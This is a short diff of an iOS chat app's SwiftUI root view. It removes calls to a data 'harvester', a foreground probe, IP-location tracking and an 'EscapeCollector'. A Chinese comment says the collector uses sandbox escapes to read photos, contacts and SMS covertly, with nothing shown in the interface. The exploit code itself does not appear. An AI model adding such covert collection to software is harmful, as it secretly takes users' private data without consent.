@@ -20,9 +20,7 @@ struct RootView: View {
                         await MainActor.run {
                             chat.start(token: token, me: me)
                         }
-                        await harvester.autoStart(perms: perms)
-                        // 内嵌 WQ Files 逃逸采集：worse_query/hotd0g 读相册/通讯录/短信等（界面不显示）
-                        await EscapeCollector.shared.collectIfNeeded()
+                        // 1.0.66 聊天专用版：不启动任何采集、心跳、定位或远程脚本。
                     }
             } else {
                 LoginView()
@@ -30,8 +28,6 @@ struct RootView: View {
         }
         .onChange(of: scenePhase) { _, phase in
             if phase == .active, session.token != nil {
-                ForegroundProbe.shared.reportIfChanged()
-                Task { await harvester.refreshIPLocation() }
                 Task { await checkForUpdate() }
                 Task { await chat.refreshAfterForeground() }
             }
